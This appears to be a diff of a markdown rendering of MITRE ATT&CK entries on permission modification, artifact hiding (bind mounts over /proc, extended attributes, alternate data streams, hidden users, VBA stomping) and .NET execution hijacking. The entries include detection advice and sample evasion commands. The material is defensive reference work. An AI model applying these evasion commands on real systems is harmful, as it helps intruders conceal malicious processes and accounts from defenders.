 Monitor and investigate attempts to modify ACLs and file/directory ownership. Many of the commands used to modify ACLs and file/directory ownership are built-in system utilities and may generate a high false positive alert rate, so compare against baseline knowledge for how systems are typically used and correlate modification events with other indications of malicious activity where possible.
 
 Consider enabling file/directory permission change auditing on folders containing key binary/configuration files. For example, Windows Security Log events (Event ID 4670) are created when DACLs are modified.(Citation: EventTracker File Permissions Feb 2014)
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -1111,7 +1053,6 @@ Consider enabling file/directory permission change auditing on folders containin
 >> Most Linux and Linux-based platforms provide a standard set of permission groups (user, group, and other) and a standard set of permissions (read, write, and execute) that are applied to each group. While nuances of each platform’s permissions implementation may vary, most of the platforms provide two primary commands used to manipulate file and directory ACLs: <code>chown</code> (short for change owner), and <code>chmod</code> (short for change mode).
 >> 
 >> Adversarial may use these commands to make themselves the owner of files and directories or change the mode if current permissions allow it. They could subsequently lock others out of the file. Specific file and directory modifications may be a required step for many techniques, such as establishing Persistence via [Unix Shell Configuration Modification](https://attack.mitre.org/techniques/T1546/004) or tainting/hijacking other instrumental binary/configuration files via [Hijack Execution Flow](https://attack.mitre.org/techniques/T1574).(Citation: 20 macOS Common Tools and Techniques) 
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -1119,8 +1060,7 @@ Consider enabling file/directory permission change auditing on folders containin
 >> Monitor and investigate attempts to modify ACLs and file/directory ownership. Many of the commands used to modify ACLs and file/directory ownership are built-in system utilities and may generate a high false positive alert rate, so compare against baseline knowledge for how systems are typically used and correlate modification events with other indications of malicious activity where possible. Commonly abused command arguments include <code>chmod +x</code>, <code>chmod -R 755</code>, and <code>chmod 777</code>.(Citation: 20 macOS Common Tools and Techniques) 
 >> 
 >> Consider enabling file/directory permission change auditing on folders containing key binary/configuration files.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -1135,7 +1075,6 @@ Consider enabling file/directory permission change auditing on folders containin
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1222.001 - File and Directory Permissions Modification: Windows File and Directory Permissions Modification</summary>
@@ -1149,7 +1088,6 @@ Consider enabling file/directory permission change auditing on folders containin
 >> Windows implements file and directory ACLs as Discretionary Access Control Lists (DACLs).(Citation: Microsoft DACL May 2018) Similar to a standard ACL, DACLs identifies the accounts that are allowed or denied access to a securable object. When an attempt is made to access a securable object, the system checks the access control entries in the DACL in order. If a matching entry is found, access to the object is granted. Otherwise, access is denied.(Citation: Microsoft Access Control Lists May 2018)
 >> 
 >> Adversaries can interact with the DACLs using built-in Windows commands, such as `icacls`, `cacls`, `takeown`, and `attrib`, which can grant adversaries higher permissions on specific files and folders. Further, [PowerShell](https://attack.mitre.org/techniques/T1059/001) provides cmdlets that can be used to retrieve or modify file and directory DACLs. Specific file and directory modifications may be a required step for many techniques, such as establishing Persistence via [Accessibility Features](https://attack.mitre.org/techniques/T1546/008), [Boot or Logon Initialization Scripts](https://attack.mitre.org/techniques/T1037), or tainting/hijacking other instrumental binary/configuration files via [Hijack Execution Flow](https://attack.mitre.org/techniques/T1574).
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -1157,8 +1095,7 @@ Consider enabling file/directory permission change auditing on folders containin
 >> Monitor and investigate attempts to modify DACLs and file/directory ownership. Many of the commands used to modify DACLs and file/directory ownership are built-in system utilities and may generate a high false positive alert rate, so compare against baseline knowledge for how systems are typically used and correlate modification events with other indications of malicious activity where possible.
 >> 
 >> Consider enabling file/directory permission change auditing on folders containing key binary/configuration files. For example, Windows Security Log events (Event ID 4670) are created when DACLs are modified.(Citation: EventTracker File Permissions Feb 2014)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -1174,7 +1111,6 @@ Consider enabling file/directory permission change auditing on folders containin
 >>
 >>```
 >></details>
->
 ></details>
 >
 </details>
@@ -1194,7 +1130,6 @@ Adversaries may also attempt to hide artifacts associated with malicious behavio
 <details><summary>Detection</summary>
 
 Monitor files, processes, and command-line arguments for actions indicative of hidden artifacts. Monitor event and authentication logs for records of hidden artifacts being used. Monitor the file system and shell commands for hidden attribute usage.
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -1230,14 +1165,12 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >> Adversaries may abuse bind mounts on file structures to hide their activity and artifacts from native utilities. A bind mount maps a directory or file from one location on the filesystem to another, similar to a shortcut on Windows. It’s commonly used to provide access to specific files or directories across different environments, such as inside containers or chroot environments, and requires sudo access. 
 >> 
 >> Adversaries may use bind mounts to map either an empty directory or a benign `/proc` directory to a malicious process’s `/proc` directory. Using the commands `mount –o bind /proc/benign-process /proc/malicious-process` (or `mount –B`), the malicious process's `/proc` directory is overlayed with the contents of a benign process's `/proc` directory. When system utilities query process activity, such as `ps` and `top`, the kernel follows the bind mount and presents the benign directory’s contents instead of the malicious process's actual `/proc` directory. As a result, these utilities display information that appears to come from the benign process, effectively hiding the malicious process's metadata, executable, or other artifacts from detection.(Citation: Cado Security Commando Cat 2024)(Citation: Ahn Lab CoinMiner 2023)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -1252,7 +1185,6 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1564.008 - Hide Artifacts: Email Hiding Rules</summary>
@@ -1268,7 +1200,6 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >> Any user or administrator within the organization (or adversary with valid credentials) may be able to create rules to automatically move or delete emails. These rules can be abused to impair/delay detection had the email content been immediately seen by a user or defender. Malicious rules commonly filter out emails based on key words (such as <code>malware</code>, <code>suspicious</code>, <code>phish</code>, and <code>hack</code>) found in message bodies and subject lines. (Citation: Microsoft Cloud App Security)
 >> 
 >> In some environments, administrators may be able to enable email rules that operate organization-wide rather than on individual inboxes. For example, Microsoft Exchange supports transport rules that evaluate all mail an organization receives against user-specified conditions, then performs a user-specified action on mail that adheres to those conditions.(Citation: Microsoft Mail Flow Rules 2023) Adversaries that abuse such features may be able to automatically modify or delete all emails related to specific topics (such as internal security incident notifications).
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -1276,8 +1207,7 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >> Monitor email clients and applications for suspicious activity, such as missing messages or abnormal configuration and/or log entries.
 >> 
 >> On Windows systems, monitor for creation of suspicious inbox rules through the use of the <code>New-InboxRule</code> and <code>Set-InboxRule</code> PowerShell cmdlets.(Citation: Microsoft BEC Campaign) On MacOS systems, monitor for modifications to the <code>RulesActiveState.plist</code>, <code>SyncedRules.plist</code>, <code>UnsyncedRules.plist</code>, and <code>MessageRules.plist</code> files.(Citation: MacOS Email Rules)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -1292,7 +1222,6 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1564.014 - Hide Artifacts: Extended Attributes</summary>
@@ -1304,14 +1233,12 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >> Adversaries may abuse extended attributes (xattrs) on macOS and Linux to hide their malicious data in order to evade detection. Extended attributes are key-value pairs of file and directory metadata used by both macOS and Linux. They are not visible through standard tools like `Finder`,  `ls`, or `cat` and require utilities such as `xattr` (macOS) or `getfattr` (Linux) for inspection. Operating systems and applications use xattrs for tagging, integrity checks, and access control. On Linux, xattrs are organized into namespaces such as `user.` (user permissions), `trusted.` (root permissions), `security.`, and `system.`, each with specific permissions. On macOS, xattrs are flat strings without namespace prefixes, commonly prefixed with `com.apple.*` (e.g., `com.apple.quarantine`, `com.apple.metadata:_kMDItemUserTags`) and used by system features like Gatekeeper and Spotlight.(Citation: Establishing persistence using extended attributes on Linux)
 >> 
 >> An adversary may leverage xattrs by embedding a second-stage payload into the extended attribute of a legitimate file. On macOS, a payload can be embedded into a custom attribute using the `xattr` command. A separate loader can retrieve the attribute with `xattr -p`, decode the content, and execute it using a scripting interpreter. On Linux, an adversary may use `setfattr` to write a payload into the `user.` namespace of a legitimate file. A loader script can later extract the payload with `getfattr --only-values`, decode it, and execute it using bash or another interpreter. In both cases, because the primary file content remains unchanged, security tools and integrity checks that do not inspect extended attributes will observe the original file hash, allowing the malicious payload to evade detection.(Citation: Low GroupIB xattrs nov 2024)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -1326,7 +1253,6 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1564.012 - Hide Artifacts: File/Path Exclusions</summary>
@@ -1338,14 +1264,12 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >> Adversaries may attempt to hide their file-based artifacts by writing them to specific folders or file names excluded from antivirus (AV) scanning and other defensive capabilities. AV and other file-based scanners often include exclusions to optimize performance as well as ease installation and legitimate use of applications. These exclusions may be contextual (e.g., scans are only initiated in response to specific triggering events/alerts), but are also often hardcoded strings referencing specific folders and/or files assumed to be trusted and legitimate.(Citation: Microsoft File Folder Exclusions)
 >> 
 >> Adversaries may abuse these exclusions to hide their file-based artifacts. For example, rather than  tampering with tool settings to add a new exclusion (i.e., [Disable or Modify Tools](https://attack.mitre.org/techniques/T1562/001)), adversaries may drop their file-based payloads in default or otherwise well-known exclusions. Adversaries may also use [Security Software Discovery](https://attack.mitre.org/techniques/T1518/001) and other [Discovery](https://attack.mitre.org/tactics/TA0007)/[Reconnaissance](https://attack.mitre.org/tactics/TA0043) activities to both discover and verify existing exclusions in a victim environment.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -1358,7 +1282,6 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1564.005 - Hide Artifacts: Hidden File System</summary>
@@ -1370,14 +1293,12 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >> Adversaries may use a hidden file system to conceal malicious activity from users and security tools. File systems provide a structure to store and access data from physical storage. Typically, a user engages with a file system through applications that allow them to access files and directories, which are an abstraction from their physical location (ex: disk sector). Standard file systems include FAT, NTFS, ext4, and APFS. File systems can also contain other structures, such as the Volume Boot Record (VBR) and Master File Table (MFT) in NTFS.(Citation: MalwareTech VFS Nov 2014)
 >> 
 >> Adversaries may use their own abstracted file system, separate from the standard file system present on the infected system. In doing so, adversaries can hide the presence of malicious components and file input/output from security tools. Hidden file systems, sometimes referred to as virtual file systems, can be implemented in numerous ways. One implementation would be to store a file system in reserved disk space unused by disk structures or standard file system partitions.(Citation: MalwareTech VFS Nov 2014)(Citation: FireEye Bootkits) Another implementation could be for an adversary to drop their own portable partition image as a file on top of the standard file system.(Citation: ESET ComRAT May 2020) Adversaries may also fragment files across the existing file system structure in non-standard ways.(Citation: Kaspersky Equation QA)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Detecting the use of a hidden file system may be exceptionally difficult depending on the implementation. Emphasis may be placed on detecting related aspects of the adversary lifecycle, such as how malware interacts with the hidden file system or how a hidden file system is loaded. Consider looking for anomalous interactions with the Registry or with a particular file on disk. Likewise, if the hidden file system is loaded on boot from reserved disk space, consider shifting focus to detecting [Bootkit](https://attack.mitre.org/techniques/T1542/003) activity.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -1392,7 +1313,6 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1564.001 - Hide Artifacts: Hidden Files and Directories</summary>
@@ -1408,14 +1328,12 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >> Files on macOS can also be marked with the UF_HIDDEN flag which prevents them from being seen in Finder.app, but still allows them to be seen in Terminal.app (Citation: WireLurker). On Windows, users can mark specific files as hidden by using the attrib.exe binary. Many applications create these hidden files and folders to store information so that it doesn’t clutter up the user’s workspace. For example, SSH utilities create a .ssh folder that’s hidden and contains the user’s known hosts and keys.
 >> 
 >> Adversaries can use this to their advantage to hide files and folders anywhere on the system and evading a typical user or system analysis that does not incorporate investigation of hidden files.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Monitor the file system and shell commands for files being created with a leading "." and the Windows command-line use of attrib.exe to add the hidden attribute.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -1431,7 +1349,6 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1564.002 - Hide Artifacts: Hidden Users</summary>
@@ -1447,7 +1364,6 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >> Adversaries may similarly hide user accounts in Windows. Adversaries can set the <code>HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon\SpecialAccounts\UserList</code> Registry key value to <code>0</code> for a specific user to prevent that user from being listed on the logon screen.(Citation: FireEye SMOKEDHAM June 2021)(Citation: US-CERT TA18-074A)
 >> 
 >> On Linux systems, adversaries may hide user accounts from the login screen, also referred to as the greeter. The method an adversary may use depends on which Display Manager the distribution is currently using. For example, on an Ubuntu system using the GNOME Display Manger (GDM), accounts may be hidden from the greeter using the <code>gsettings</code> command (ex: <code>sudo -u gdm gsettings set org.gnome.login-screen disable-user-list true</code>).(Citation: Hide GDM User Accounts) Display Managers are not anchored to specific distributions and may be changed by a user or adversary.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -1457,8 +1373,7 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >> Monitor processes and command-line events for actions that could be taken to add a new user and subsequently hide it from login screens. Monitor Registry events for modifications to the <code>HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon\SpecialAccounts\UserList</code> key.
 >> 
 >> In macOS, monitor for commands, processes, and file activity in combination with a user that has a userID under 500.(Citation: Cybereason OSX Pirrit) Monitor for modifications to set the <code>Hide500Users</code> key value to <code>TRUE</code> in the <code>/Library/Preferences/com.apple.loginwindow</code> plist file. Monitor the command line for usage of the <code>dscl . create</code> command with the <code>IsHidden</code> attribute set to <code>1</code>.(Citation: Apple Support Hide a User Account) 
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -1476,7 +1391,6 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1564.003 - Hide Artifacts: Hidden Window</summary>
@@ -1496,14 +1410,12 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >> The Windows Registry can also be edited to hide application windows from the current user. For example, by setting the `WindowPosition` subkey in the `HKEY_CURRENT_USER\Console\%SystemRoot%_System32_WindowsPowerShell_v1.0_PowerShell.exe` Registry key to a maximum value, PowerShell windows will open off screen and be hidden.(Citation: Cantoris Computing)
 >> 
 >> In addition, Windows supports the `CreateDesktop()` API that can create a hidden desktop window with its own corresponding <code>explorer.exe</code> process.(Citation: Hidden VNC)(Citation: Anatomy of an hVNC Attack)  All applications running on the hidden desktop window, such as a hidden VNC (hVNC) session,(Citation: Hidden VNC) will be invisible to other desktops windows.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Monitor processes and command-line arguments for actions indicative of hidden windows. In Windows, enable and configure event logging and PowerShell logging to check for the hidden window style. In MacOS, plist files are ASCII text files with a specific format, so they're relatively easy to parse. File monitoring can check for the <code>apple.awt.UIElement</code> or any other suspicious plist tag in plist files and flag them.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -1520,7 +1432,6 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1564.011 - Hide Artifacts: Ignore Process Interrupts</summary>
@@ -1534,14 +1445,12 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >> Adversaries may invoke processes using `nohup`, [PowerShell](https://attack.mitre.org/techniques/T1059/001) `-ErrorAction SilentlyContinue`, or similar commands that may be immune to hangups.(Citation: nohup Linux Man)(Citation: Microsoft PowerShell SilentlyContinue) This may enable malicious commands and malware to continue execution through system events that would otherwise terminate its execution, such as users logging off or the termination of its C2 network connection.
 >> 
 >> Hiding from process interrupt signals may allow malware to continue execution, but unlike [Trap](https://attack.mitre.org/techniques/T1546/005) this does not establish [Persistence](https://attack.mitre.org/tactics/TA0003) since the process will not be re-invoked once actually terminated.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -1555,7 +1464,6 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1564.004 - Hide Artifacts: NTFS File Attributes</summary>
@@ -1567,7 +1475,6 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >> Adversaries may use NTFS file attributes to hide their malicious data in order to evade detection. Every New Technology File System (NTFS) formatted partition contains a Master File Table (MFT) that maintains a record for every file/directory on the partition. (Citation: SpectorOps Host-Based Jul 2017) Within MFT entries are file attributes, (Citation: Microsoft NTFS File Attributes Aug 2010) such as Extended Attributes (EA) and Data [known as Alternate Data Streams (ADSs) when more than one Data attribute is present], that can be used to store arbitrary data (and even complete files). (Citation: SpectorOps Host-Based Jul 2017) (Citation: Microsoft File Streams) (Citation: MalwareBytes ADS July 2015) (Citation: Microsoft ADS Mar 2014)
 >> 
 >> Adversaries may store malicious data or binaries in file attribute metadata instead of directly in files. This may be done to evade some defenses, such as static indicator scanning tools and anti-virus. (Citation: Journey into IR ZeroAccess NTFS EA) (Citation: MalwareBytes ADS July 2015)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -1577,8 +1484,7 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >> There are many ways to create and interact with ADSs using Windows utilities. Monitor for operations (execution, copies, etc.) with file names that contain colons. This syntax (ex: <code>file.ext:ads[.ext]</code>) is commonly associated with ADSs. (Citation: Microsoft ADS Mar 2014) (Citation: Oddvar Moe ADS1 Jan 2018) (Citation: Oddvar Moe ADS2 Apr 2018) For a more exhaustive list of utilities that can be used to execute and create ADSs, see https://gist.github.com/api0cradle/cdd2d0d0ec9abb686f0e89306e277b8f.
 >> 
 >> The Streams tool of Sysinternals can be used to uncover files with ADSs. The <code>dir /r</code> command can also be used to display ADSs. (Citation: Symantec ADS May 2009) Many PowerShell commands (such as Get-Item, Set-Item, Remove-Item, and Get-ChildItem) can also accept a <code>-stream</code> parameter to interact with ADSs. (Citation: MalwareBytes ADS July 2015) (Citation: Microsoft ADS Mar 2014)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -1595,7 +1501,6 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1564.010 - Hide Artifacts: Process Argument Spoofing</summary>
@@ -1611,7 +1516,6 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >> Adversaries may also execute a process with malicious command-line arguments then patch the memory with benign arguments that may bypass subsequent process memory analysis.(Citation: FireEye FiveHands April 2021)
 >> 
 >> This behavior may also be combined with other tricks (such as [Parent PID Spoofing](https://attack.mitre.org/techniques/T1134/004)) to manipulate or further evade process-based detections.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -1619,8 +1523,7 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >> Detection of process argument spoofing may be difficult as adversaries may momentarily modify stored arguments used for malicious execution. These changes may bypass process creation detection and/or later process memory analysis. Consider monitoring for [Process Hollowing](https://attack.mitre.org/techniques/T1055/012), which includes monitoring for process creation (especially those in a suspended state) as well as access and/or modifications of these processes (especially by the parent process) via Windows API calls.(Citation: Nviso Spoof Command Line 2020)(Citation: Mandiant Endpoint Evading 2019)
 >> 
 >> Analyze process behavior to determine if a process is performing actions it usually does not and/or do no align with its logged command-line arguments.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -1633,7 +1536,6 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1564.009 - Hide Artifacts: Resource Forking</summary>
@@ -1645,7 +1547,6 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >> Adversaries may abuse resource forks to hide malicious code or executables to evade detection and bypass security applications. A resource fork provides applications a structured way to store resources such as thumbnail images, menu definitions, icons, dialog boxes, and code.(Citation: macOS Hierarchical File System Overview) Usage of a resource fork is identifiable when displaying a file’s extended attributes, using <code>ls -l@</code> or <code>xattr -l</code> commands. Resource forks have been deprecated and replaced with the application bundle structure. Non-localized resources are placed at the top level directory of an application bundle, while localized resources are placed in the <code>/Resources</code> folder.(Citation: Resource and Data Forks)(Citation: ELC Extended Attributes)
 >> 
 >> Adversaries can use resource forks to hide malicious data that may otherwise be stored directly in files. Adversaries can execute content with an attached resource fork, at a specified offset, that is moved to an executable location then invoked. Resource fork content may also be obfuscated/encrypted until execution.(Citation: sentinellabs resource named fork 2020)(Citation: tau bundlore erika noerenberg 2020)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -1653,8 +1554,7 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >> Identify files with the <code>com.apple.ResourceFork</code> extended attribute and large data amounts stored in resource forks. 
 >> 
 >> Monitor command-line activity leveraging the use of resource forks, especially those immediately followed by potentially malicious activity such as creating network connections. 
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -1670,7 +1570,6 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1564.006 - Hide Artifacts: Run Virtual Instance</summary>
@@ -1684,7 +1583,6 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >> Adversaries may utilize native support for virtualization (ex: Hyper-V) or drop the necessary files to run a virtual instance (ex: VirtualBox binaries). After running a virtual instance, adversaries may create a shared folder between the guest and host with permissions that enable the virtual instance to interact with the host file system.(Citation: Sophos Ragnar May 2020)
 >> 
 >> In VMWare environments, adversaries may leverage the vCenter console to create new virtual machines. However, they may also create virtual machines directly on ESXi servers by running a valid `.vmx` file with the `/bin/vmx` utility. Adding this command to `/etc/rc.local.d/local.sh` (i.e., [RC Scripts](https://attack.mitre.org/techniques/T1037/004)) will cause the VM to persistently restart.(Citation: vNinja Rogue VMs 2024) Creating a VM this way prevents it from appearing in the vCenter console or in the output to the `vim-cmd vmsvc/getallvms` command on the ESXi server, thereby hiding it from typical administrative activities.(Citation: MITRE VMware Abuse 2024)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -1696,8 +1594,7 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >> Monitor for commands which enable hypervisors such as Hyper-V.  If virtualization software is installed by the adversary, the Registry may provide detection opportunities. Consider monitoring for [Windows Service](https://attack.mitre.org/techniques/T1543/003), with respect to virtualization software. 
 >> 
 >> Benign usage of virtualization technology is common in enterprise environments, data and events should not be viewed in isolation, but as part of a chain of behavior.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -1715,7 +1612,6 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1564.007 - Hide Artifacts: VBA Stomping</summary>
@@ -1729,7 +1625,6 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >> MS Office documents with embedded VBA content store source code inside of module streams. Each module stream has a <code>PerformanceCache</code> that stores a separate compiled version of the VBA source code known as p-code. The p-code is executed when the MS Office version specified in the <code>_VBA_PROJECT</code> stream (which contains the version-dependent description of the VBA project) matches the version of the host MS Office application.(Citation: Evil Clippy May 2019)(Citation: Microsoft _VBA_PROJECT Stream)
 >> 
 >> An adversary may hide malicious VBA code by overwriting the VBA source code location with zero’s, benign code, or random bytes while leaving the previously compiled malicious p-code. Tools that scan for malicious VBA source code may be bypassed as the unwanted code is hidden in the compiled p-code. If the VBA source code is removed, some tools might even think that there are no macros present. If there is a version match between the <code>_VBA_PROJECT</code> stream and host MS Office application, the p-code will be executed, otherwise the benign VBA source code will be decompressed and recompiled to p-code, thus removing malicious p-code and potentially bypassing dynamic analysis.(Citation: Walmart Roberts Oct 2018)(Citation: FireEye VBA stomp Feb 2020)(Citation: pcodedmp Bontchev)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -1737,8 +1632,7 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >> Detection efforts should be placed finding differences between VBA source code and p-code.(Citation: Walmart Roberts Oct 2018) VBA code can be extracted from p-code before execution with tools such as the pcodedmp disassembler. The oletools toolkit leverages the pcodedmp disassembler to detect VBA stomping by comparing keywords present in the VBA source code and p-code.(Citation: pcodedmp Bontchev)(Citation: oletools toolkit)
 >> 
 >> If the document is opened with a Graphical User Interface (GUI) the malicious p-code is decompiled and may be viewed. However, if the <code>PROJECT</code> stream, which specifies the project properties, is modified in a specific way the decompiled VBA code will not be displayed. For example, adding a module name that is undefined to the <code>PROJECT</code> stream will inhibit attempts of reading the VBA source code through the GUI.(Citation: FireEye VBA stomp Feb 2020)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -1752,7 +1646,6 @@ Monitor files, processes, and command-line arguments for actions indicative of h
 >>
 >>```
 >></details>
->
 ></details>
 >
 </details>
@@ -1782,7 +1675,6 @@ Monitor processes for unusual activity (e.g., a process that does not use the ne
 Service changes are reflected in the Registry. Modification to existing services should not occur frequently. If a service binary path or failure parameters are changed to values that are not typical for that service and does not correlate with software updates, then it may be due to malicious activity. Data and events should not be viewed in isolation, but as part of a chain of behavior that could lead to other activities, such as network connections made for Command and Control, learning details about the environment through Discovery, and Lateral Movement.
 
 Tools such as Sysinternals Autoruns may also be used to detect system changes that could be attempts at persistence, including listing current service information. (Citation: Autoruns for Windows) Suspicious program execution through services may show up as outlier processes that have not been seen before when compared against historical data.
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -1812,14 +1704,12 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >> Adversaries may execute their own malicious payloads by hijacking how the .NET `AppDomainManager` loads assemblies. The .NET framework uses the `AppDomainManager` class to create and manage one or more isolated runtime environments (called application domains) inside a process to host the execution of .NET applications. Assemblies (`.exe` or `.dll` binaries compiled to run as .NET code) may be loaded into an application domain as executable code.(Citation: Microsoft App Domains) 
 >> 
 >> Known as "AppDomainManager injection," adversaries may execute arbitrary code by hijacking how .NET applications load assemblies. For example, malware may create a custom application domain inside a target process to load and execute an arbitrary assembly. Alternatively, configuration files (`.config`) or process environment variables that define .NET runtime settings may be tampered with to instruct otherwise benign .NET applications to load a malicious assembly (identified by name) into the target process.(Citation: PenTestLabs AppDomainManagerInject)(Citation: PwC Yellow Liderc)(Citation: Rapid7 AppDomain Manager Injection)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -1834,7 +1724,6 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1574.012 - Hijack Execution Flow: COR_PROFILER</summary>
@@ -1848,14 +1737,12 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >> The COR_PROFILER environment variable can be set at various scopes (system, user, or process) resulting in different levels of influence. System and user-wide environment variable scopes are specified in the Registry, where a [Component Object Model](https://attack.mitre.org/techniques/T1559/001) (COM) object can be registered as a profiler DLL. A process scope COR_PROFILER can also be created in-memory without modifying the Registry. Starting with .NET Framework 4, the profiling DLL does not need to be registered as long as the location of the DLL is specified in the COR_PROFILER_PATH environment variable.(Citation: Microsoft COR_PROFILER Feb 2013)
 >> 
 >> Adversaries may abuse COR_PROFILER to establish persistence that executes a malicious DLL in the context of all .NET processes every time the CLR is invoked. The COR_PROFILER can also be used to elevate privileges (ex: [Bypass User Account Control](https://attack.mitre.org/techniques/T1548/002)) if the victim .NET process executes at a higher permission level, as well as to hook and [Impair Defenses](https://attack.mitre.org/techniques/T1562) provided by .NET processes.(Citation: RedCanary Mockingbird May 2020)(Citation: Red Canary COR_PROFILER May 2020)(Citation: Almond COR_PROFILER Apr 2019)(Citation: GitHub OmerYa Invisi-Shell)(Citation: subTee .NET Profilers May 2017)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> For detecting system and user scope abuse of the COR_PROFILER, monitor the Registry for changes to COR_ENABLE_PROFILING, COR_PROFILER, and COR_PROFILER_PATH that correspond to system and user environment variables that do not correlate to known developer tools. Extra scrutiny should be placed on suspicious modification of these Registry keys by command line tools like wmic.exe, setx.exe, and [Reg](https://attack.mitre.org/software/S0075), monitoring for command-line arguments indicating a change to COR_PROFILER variables may aid in detection. For system, user, and process scope abuse of the COR_PROFILER, monitor for new suspicious unmanaged profiling DLLs loading into .NET processes shortly after the CLR causing abnormal process behavior.(Citation: Red Canary COR_PROFILER May 2020) Consider monitoring for DLL files that are associated with COR_PROFILER environment variables.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -1871,7 +1758,6 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >>
 >>```
 >></details>
->
 ></details>
 >
